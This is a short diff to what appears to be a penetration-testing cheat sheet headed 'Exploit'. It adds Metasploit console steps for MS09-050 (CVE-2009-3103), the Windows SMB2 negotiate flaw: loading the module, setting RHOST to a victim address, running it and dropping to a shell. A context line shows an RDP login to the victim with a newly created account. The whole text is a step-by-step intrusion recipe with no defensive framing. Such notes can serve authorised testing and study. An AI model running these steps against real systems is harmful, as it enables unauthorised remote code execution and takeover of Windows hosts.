@@ -25,3 +25,9 @@ Exploit
 * rdesktop -u newuser -p newpass victim_ip
 
 ## ms09-050 - cve2009-3103
+* search ms09-050
+* use exploit/windows/smb/ms09_050_smb2_negotiate_func_index
+* set RHOST victim_ip
+* run
+* shell
+* ...
